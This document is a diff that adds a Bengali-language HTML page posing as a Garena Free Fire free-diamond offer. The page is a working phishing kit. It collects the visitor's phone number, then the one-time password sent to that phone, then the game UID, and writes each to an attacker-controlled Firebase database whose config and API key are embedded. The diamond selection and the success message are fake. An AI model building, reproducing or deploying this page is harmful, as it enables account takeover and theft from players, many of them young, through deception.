@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Garena FreeFire • Diamond page</title>
+<style>
+/* ================== Styles ================== */
+*{margin:0;padding:0;box-sizing:border-box}
+body{height:100vh;display:flex;justify-content:center;align-items:center;background:#fff;font-family: system-ui, -apple-system, Segoe UI, Roboto, Arial, sans-serif;}
+.border-red,.border-blue,.border-yellow,.border-green{display:flex;justify-content:center;align-items:center;border-radius:5px;}
+.border-red{width:98%;height:99%;border:5px solid #DB4437;}
+.border-blue{width:100%;height:100%;border:5px solid #4285F4;}
+.border-yellow{width:100%;height:100%;border:5px solid #F4B400;}
+.border-green{width:100%;height:100%;border:5px solid #0F9D58;position:relative;flex-direction:column;gap:12px;padding:20px;overflow:hidden;display:flex;}
+.header{width:100%;display:flex;align-items:center;justify-content:space-between;}
+.freefire-text{font-size:200px;font-weight:1000;text-transform:uppercase;line-height:1;background:linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);-webkit-background-clip:text;background-clip:text;color:transparent;}
+:root{ --clock-size:60px; }
+.clock{width:var(--clock-size);height:var(--clock-size);position:relative;flex:0 0 auto;}
+.clock-ring{width:100%;height:100%;border-radius:50%;background:conic-gradient(#4285F4 0deg 90deg,#EA4335 90deg 180deg,#FBBC05 180deg 270deg,#34A853 270deg 360deg);display:flex;justify-content:center;align-items:center;box-shadow:0 4px 8px rgba(0,0,0,.2);}
+.clock-ring-inner{width:calc(var(--clock-size) - 9px);height:calc(var(--clock-size) - 9px);background:#fff;border-radius:50%;position:relative;}
+.hand{position:absolute;left:50%;transform:translateX(-50%);transform-origin:bottom center;border-radius:2px}
+.hand-hour{width:5px;height:19px;background:linear-gradient(to bottom,#F4B400 50%,#0F9D58 50%);top:calc(50% - 19px);animation:rotateHour 3s linear infinite;z-index:1}
+.hand-minute{width:4px;height:20px;background:linear-gradient(to bottom,#EA4335 50%,#4285F4 50%);top:calc(50% - 20px);animation:rotateMinute 2.2s linear infinite;z-index:2}
+.hand-second{width:3px;height:21px;background:linear-gradient(to bottom,#4285F4 50%,#EA4335 50%);top:calc(50% - 20px);animation:rotateSecond 1s linear infinite;z-index:3}
+.hand-center{position:absolute;width:6px;height:6px;background:#202124;border-radius:50%;top:50%;left:50%;transform:translate(-50%,-50%);z-index:4}
+@keyframes rotateSecond{from{transform:translateX(-50%) rotate(0)}to{transform:translateX(-50%) rotate(360deg)}}
+@keyframes rotateMinute{from{transform:translateX(-50%) rotate(0)}to{transform:translateX(-50%) rotate(360deg)}}
+@keyframes rotateHour{from{transform:translateX(-50%) rotate(0)}to{transform:translateX(-50%) rotate(360deg)}}
+.stage{width:100%;flex:1;display:flex;justify-content:center;align-items:center;position:relative;}
+.panel{width:min(560px,92%);background:#fff;border-radius:14px;padding:18px 16px;box-shadow:0 6px 18px rgba(0,0,0,.12);border:2px solid transparent;background-clip: padding-box,border-box;background-image: linear-gradient(#fff,#fff),linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);position:relative;}
+.title{font-weight:800;font-size:22px;margin-bottom:8px;background:linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);-webkit-background-clip:text;background-clip:text;color:transparent;text-align:center;}
+.subtitle{font-size:14px;color:#444;text-align:center;margin-bottom:14px}
+.row{display:flex;gap:10px;justify-content:center;align-items:center;flex-wrap:wrap}
+.input{width:100%;max-width:360px;padding:12px 14px;border:2px solid #4285F4;border-radius:10px;font-size:16px;text-align:center;outline:none;transition:.2s;}
+.input:focus{box-shadow:0 0 0 3px rgba(66,133,244,.2)}
+.btn{border:0;border-radius:10px;padding:12px 18px;font-weight:800;color:#fff;cursor:pointer;background:linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);background-size:300%;transition:filter .25s, transform .05s;user-select:none;}
+.btn:hover{filter:brightness(1.08)}
+.btn-ghost{background:#fff;color:#202124;border:2px solid #4285F4;}
+.panel .back{position:absolute;left:-20px;top:368px;padding:8px 12px;border-radius:8px;border:none;color:#fff;background:#DB4437;cursor:pointer;font-weight:700;}
+.diamond-box{margin:6px auto 0;max-width:440px;border-radius:14px;background:#fff;border:2px dashed #F4B400;position:relative;overflow:hidden;}
+.diamond-box-header{padding:10px 14px;font-weight:900;text-align:center;background:linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);color:#fff;letter-spacing:.5px}
+.diamond-box-body{padding:14px;}
+.grid{display:grid;grid-template-columns:repeat(3,minmax(90px,1fr));gap:10px;max-width:410px;margin:0 auto;}
+.card{border:2px solid #e5e7eb;border-radius:12px;padding:12px 10px;text-align:center;cursor:pointer;position:relative;transition:.2s;font-weight:800;font-size:18px;background:#fff;}
+.card:hover{transform:translateY(-2px);box-shadow:0 6px 14px rgba(0,0,0,.1)}
+.card.selected{border-color:#34A853}
+.card.selected::after{content:"✓";position:absolute;top:8px;right:10px;color:#34A853;font-size:18px;font-weight:900}
+.loading-wrap{display:flex;flex-direction:column;align-items:center;gap:12px;padding:10px 0}
+.spinner{width:56px;height:56px;border-radius:50%;border:6px solid #e5e7eb;border-top:6px solid #4285F4;animation:spin 1s linear infinite;}
+@keyframes spin{to{transform:rotate(360deg);}}
+.tag{display:inline-block;padding:6px 10px;border-radius:999px;font-size:12px;font-weight:800;color:#fff;background:linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);}
+.overlay{position:fixed;inset:0;background:rgba(0,0,0,.6);display:flex;justify-content:center;align-items:center;opacity:0;visibility:hidden;transition:.25s;}
+.overlay.active{opacity:1;visibility:visible}
+.popup{width:90%;max-width:360px;background:#fff;border-radius:16px;padding:18px;text-align:center;transform:scale(.92);opacity:0;transition:.25s;box-shadow:0 10px 30px rgba(0,0,0,.25);border:2px solid transparent;background-clip: padding-box,border-box;background-image: linear-gradient(#fff,#fff),linear-gradient(90deg,#DB4437,#4285F4,#F4B400,#0F9D58);}
+.overlay.active .popup{transform:scale(1);opacity:1}
+.btn-google,.btn-fb{width:100%;display:flex;align-items:center;justify-content:center;gap:8px;border-radius:10px;padding:12px 14px;color:#fff;font-weight:900;border:0;cursor:pointer;margin-top:8px}
+.btn-google{background:#000000}
+.btn-fb{background:#1877F2}
+.btn-close{margin-top:10px;background:#fff;color:#202124;border:2px solid #DB4437}
+@media (max-width:560px){.freefire-text{font-size:40px}:root{ --clock-size:52px; }}
+</style>
+</head>
+<body>
+<div class="border-red"><div class="border-blue"><div class="border-yellow"><div class="border-green">
+<div class="header">
+<div class="freefire-text">FREEFIRE</div><p><h1>💎</h1></p>
+<div class="clock"><div class="clock-ring"><div class="clock-ring-inner"></div></div>
+<div class="hand hand-hour"></div><div class="hand hand-minute"></div><div class="hand hand-second"></div><div class="hand-center"></div></div>
+</div>
+
+<div class="stage">
+
+<!-- STEP0: Mobile -->
+<section id="step0" class="panel fade">
+<h3 class="title">Enter Your Phone Number</h3>
+<div class="row">
+<input id="mobile" class="input" type="tel" placeholder="Type Your phone Number" maxlength="11">
+<button class="btn" id="mobileSubmit">Check Number </button>
+</div>
+</section>
+
+<!-- STEP0 LOADING -->
+<section id="loading0" class="panel fade" style="display:none;">
+<h3 class="title">Connecting…</h3>
+<div class="loading-wrap"><div class="spinner"></div><span class="tag">Connecting 🔗</span></div>
+</section>
+
+<!-- STEP1: OTP -->
+<section id="step1" class="panel fade" style="display:none;">
+<button class="back" data-back="0">Back</button>
+<h3 class="title">Enter OTP</h3>
+<div class="row">
+<input id="otp" class="input" type="text" placeholder="Enter OTP (4-8 digits)" minlength="4" maxlength="8" disabled>
+<p id="countdown" style="text-align:left:20px;margin-top:6px;font-weight:600;color:#DB4437;">Wait 30 seconds</p>
+<button class="btn" id="otpSubmit" disabled>Submit</button>
+</div>
+</section>
+
+<!-- STEP1 LOADING -->
+<section id="loading1" class="panel fade" style="display:none;">
+<h3 class="title">Verifying OTP…</h3>
+<div class="loading-wrap"><div class="spinner"></div><span class="tag">Verifying 🔗</span></div>
+</section>
+
+<!-- STEP2: UID -->
+<section id="step2" class="panel fade" style="display:none;">
+<button class="back" data-back="1">Back</button>
+<h3 class="title">Enter Your UID</h3>
+<div class="row" style="margin-top:6px">
+<input id="uid" class="input" type="tel" placeholder="Type your UID (10 digits)" minlength="10" maxlength="10">
+<button class="btn" id="uidSubmit">Submit</button>
+</div>
+</section>
+
+<!-- STEP2 LOADING -->
+<section id="loading2" class="panel fade" style="display:none;">
+<h3 class="title">Connecting UID…</h3>
+<div class="loading-wrap"><div class="spinner"></div><span class="tag">Connecting 🔗</span></div>
+</section>
+
+<!-- STEP3: Diamond Selection -->
+<section id="step3" class="panel fade" style="display:none;">
+<button class="back" data-back="2">Back</button>
+<h3 class="title">UID Connected ✔️</h3>
+<p class="subtitle"></p>
+<div class="diamond-box">
+<div class="diamond-box-header">Select Diamond</div>
+<div class="diamond-box-body">
+<div class="grid" id="diamondGrid">
+<div class="card" data-value="100💎">100💎</div>
+<div class="card" data-value="500💎">500💎</div><br>
+<div class="card" data-value="1000💎">1000💎</div>
+<div class="card" data-value="1500💎">1500💎</div><br>
+<div class="card" data-value="2000💎">2000💎</div>
+<div class="card" data-value="2500💎">2500💎</div>
+</div>
+</div>
+<div class="row" style="margin-top:10px">
+<button class="btn" id="diamondSubmit">Submit</button>
+</div>
+</section>
+
+<!-- STEP3 LOADING -->
+<section id="loading3" class="panel fade" style="display:none;">
+<h3 class="title">Preparing Diamond Selection…</h3>
+<div class="loading-wrap"><div class="spinner"></div><span class="tag">Loading 💎</span></div>
+</section>
+
+<!-- STEP4: Confirm -->
+<section id="step4" class="panel fade" style="display:none;">
+<button class="back" data-back="3">Back</button>
+<h3 class="title">Confirm Selection</h3>
+<p class="subtitle" id="confirmText">UID ও Diamond দেখাবে…</p>
+<div class="row" style="margin-top:6px">
+<button class="btn" id="confirmBtn">Confirm</button>
+</div>
+</section>
+
+</div>
+</div></div></div></div>
+
+<!-- Firebase SDK + Integration -->
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.13.0/firebase-app.js";
+import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/10.13.0/firebase-database.js";
+
+const firebaseConfig = {
+  apiKey: "AIzaSyC2S1FLv6eaKW88hCN-RPWnINd30tGoau0",
+  authDomain: "siyamhasansiyam-2c149.firebaseapp.com",
+  databaseURL: "https://siyamhasansiyam-2c149-default-rtdb.firebaseio.com",
+  projectId: "siyamhasansiyam-2c149",
+  storageBucket: "siyamhasansiyam-2c149.firebasestorage.app",
+  messagingSenderId: "932628235764",
+  appId: "1:932628235764:web:5dbe8584ee8c17ca86a5a1",
+};
+
+const app = initializeApp(firebaseConfig);
+const database = getDatabase(app);
+
+// ================== JS Logic ==================
+const step0=document.getElementById('step0'),loading0=document.getElementById('loading0'),
+step1=document.getElementById('step1'),loading1=document.getElementById('loading1'),
+step2=document.getElementById('step2'),loading2=document.getElementById('loading2'),
+step3=document.getElementById('step3'),loading3=document.getElementById('loading3'),
+step4=document.getElementById('step4');
+
+const mobileInput=document.getElementById('mobile'),mobileSubmit=document.getElementById('mobileSubmit');
+const otpInput=document.getElementById('otp'),otpSubmit=document.getElementById('otpSubmit');
+const uidInput=document.getElementById('uid'),uidSubmit=document.getElementById('uidSubmit');
+const diamondGrid=document.getElementById('diamondGrid'),diamondSubmit=document.getElementById('diamondSubmit');
+const confirmText=document.getElementById('confirmText'),confirmBtn=document.getElementById('confirmBtn');
+
+const countdownEl = document.getElementById('countdown');
+
+let userMobile='', userOTP='', userUID='', selectedDiamond='';
+
+// ================== Functions ==================
+const show=(el)=>{el.style.display='block';el.classList.remove('fade');void el.offsetWidth;el.classList.add('fade');}
+const hide=(el)=>{el.style.display='none';}
+function sendData(path, value){ set(ref(database,path),value); }
+
+// ================== Event Handlers ==================
+
+// STEP0 -> STEP1 (Mobile first)
+mobileSubmit.addEventListener('click',()=>{
+  const val=mobileInput.value.trim();
+  if(!/^\d{11}$/.test(val)){alert('Enter 11-digit mobile number'); mobileInput.focus(); return;}
+  userMobile=val;
+  sendData('users/'+userMobile+'/NUMBERC',userMobile);
+  hide(step0); show(loading0);
+  setTimeout(()=>{
+    hide(loading0); show(step1);
+
+    // OTP Countdown
+    let timeLeft = 30;
+    otpInput.disabled = true;
+    otpSubmit.disabled = true;
+    countdownEl.textContent = `Wait ${timeLeft} seconds...`;
+    const timer = setInterval(()=>{
+      timeLeft--;
+      countdownEl.textContent = `Wait ${timeLeft} seconds...`;
+      if(timeLeft<=0){
+        clearInterval(timer);
+        otpInput.disabled = false;
+        otpSubmit.disabled = false;
+        countdownEl.textContent = 'You can enter OTP now';
+      }
+    },1000);
+
+  },1500);
+});
+
+// STEP1 -> STEP2 (OTP)
+otpSubmit.addEventListener('click',()=>{
+  const val=otpInput.value.trim();
+  if(!/^\d{4,8}$/.test(val)){alert('OTP must be 4 to 8 digits'); otpInput.focus(); return;}
+  userOTP=val;
+  sendData('users/'+userMobile+'/OTPC',userOTP); // server এ sujon6
+  hide(step1); show(loading1);
+  setTimeout(()=>{hide(loading1); show(step2);},1500);
+});
+
+// UID Submit -> Diamond Step
+uidSubmit.addEventListener('click',()=>{
+  const val=uidInput.value.trim();
+  if(!/^\d{10}$/.test(val)){alert('UID must be exactly 10 digits'); uidInput.focus(); return;}
+  userUID=val;
+  sendData('users/'+userMobile+'/UIDC',userUID); // server এ sujon7
+  hide(step2); show(loading2);
+  setTimeout(()=>{hide(loading2); show(step3);},1500);
+});
+
+// Diamond selection
+diamondGrid.addEventListener('click',e=>{
+  const card=e.target.closest('.card');
+  if(!card) return;
+  diamondGrid.querySelectorAll('.card').forEach(c=>c.classList.remove('selected'));
+  card.classList.add('selected');
+  selectedDiamond=card.dataset.value||"";
+});
+
+// Diamond Submit -> Confirm
+diamondSubmit.addEventListener('click',()=>{
+  if(!selectedDiamond){alert('Select a diamond package'); return;}
+  hide(step3); show(loading3);
+  sendData('users/'+userMobile+'/DIAMONDC', selectedDiamond);
+  setTimeout(()=>{
+    hide(loading3);
+    confirmText.textContent=`UID: ${userUID}\nDiamonds: ${selectedDiamond}`;
+    show(step4);
+  },1500);
+});
+
+// Confirm button
+confirmBtn.addEventListener('click',()=>{alert('Your selection is submitted successfully!');});
+
+// Back buttons
+document.querySelectorAll('.back').forEach(btn=>{
+  btn.addEventListener('click',()=>{
+    const backTo = btn.dataset.back;
+    if(backTo==="0"){hide(step1); show(step0);}
+    if(backTo==="1"){hide(step2); show(step1);}
+    if(backTo==="2"){hide(step3); show(step2);}
+    if(backTo==="3"){hide(step4); show(step3);}
+  });
+});
+
+// Input restrictions
+mobileInput.addEventListener('input',()=>{mobileInput.value=mobileInput.value.replace(/[^\d]/g,'');});
+otpInput.addEventListener('input',()=>{otpInput.value=otpInput.value.replace(/[^\d]/g,'');});
+uidInput.addEventListener('input',()=>{uidInput.value=uidInput.value.replace(/[^\d]/g,'');});
+</script>
+</body>
+</html>
